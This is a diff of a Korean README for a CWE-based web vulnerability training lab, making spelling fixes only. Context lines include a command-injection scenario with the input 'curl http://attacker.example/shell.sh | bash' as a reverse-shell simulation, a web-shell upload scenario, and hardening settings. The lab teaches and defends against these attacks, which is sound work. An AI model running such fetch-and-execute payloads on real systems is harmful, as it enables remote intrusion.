@@ -23,7 +23,7 @@ CWE(Common Weakness Enumeration) 기반 웹 취약점을 실습 환경에서 재
 | CVE  | 특정 소프트웨어·버전의 개별 취약점 | CVE-2026-43284 (Linux Kernel ESP) |
 | CWE  | 취약점 유형·패턴 분류 체계         | CWE-78 (OS Command Injection)     |
 
-이 디렉토리는 **CWE 기반** — 특정 제품이 아닌 취약점 유형 자체를 다룹니다.
+이 디렉터리는 **CWE 기반** — 특정 제품이 아닌 취약점 유형 자체를 다룹니다.
 
 ### 등록 기준
 
@@ -102,7 +102,7 @@ ansible-playbook -i <inventory 파일> setup_webshell_lab.yml --limit <대상 �
 5. 입력: curl http://attacker.example/shell.sh | bash  (리버스 셸 시뮬레이션)
 ```
 
-### 시나리오 2: File Upload → 웹셸 설치
+### 시나리오 2: File Upload → 웹쉘 설치
 
 ```
 1. backdoor.php 파일 생성:
@@ -144,12 +144,12 @@ ansible-playbook -i <inventory 파일> setup_webshell_lab.yml --limit <대상 �
 | 취약점            | 대응 방법                                                       |
 |-------------------|-----------------------------------------------------------------|
 | Command Injection | `disable_functions`, 입력 검증 (화이트리스트), escapeshellarg() |
-| File Upload       | 확장자 화이트리스트, MIME 검증, 업로드 디렉토리 PHP 실행 금지   |
+| File Upload       | 확장자 화이트리스트, MIME 검증, 업로드 디렉터리 PHP 실행 금지   |
 | Path Traversal    | `open_basedir`, realpath() 검증, chroot                         |
-| Info Disclosure   | phpinfo() 삭제, `expose_php = Off`, 에러 표시 Off               |
+| Info Disclosure   | phpinfo() 삭제, `expose_php = Off`, 오류 표시 Off               |
 | 권한 설정         | 최소 권한 (644/755), owner apache:apache, SELinux enforcing     |
 
-> `owner apache:apache`는 업로드 디렉토리처럼 웹 서버가 써야 하는 경로에만 적용하고, 코드·설정 파일은 root(또는 배포 계정) 소유로 두어 apache는 읽기만 합니다. mod_php·CGI는 웹 서버 사용자(`User`) 권한으로 실행되므로 그 사용자가 쓸 수 있는 파일은 침해 시 변조될 수 있습니다.
+> `owner apache:apache`는 업로드 디렉터리처럼 웹 서버가 써야 하는 경로에만 적용하고, 코드·설정 파일은 root(또는 배포 계정) 소유로 두어 apache는 읽기만 합니다. mod_php·CGI는 웹 서버 사용자(`User`) 권한으로 실행되므로 그 사용자가 쓸 수 있는 파일은 침해 시 변조될 수 있습니다.
 
 ### php.ini 보안 설정 (권장)
 
@@ -169,7 +169,7 @@ upload_max_filesize = 2M
 max_file_uploads = 5
 ```
 
-### httpd 설정 (업로드 디렉토리 실행 금지)
+### httpd 설정 (업로드 디렉터리 실행 금지)
 
 ```apache
 <Directory "/var/www/html/uploads">
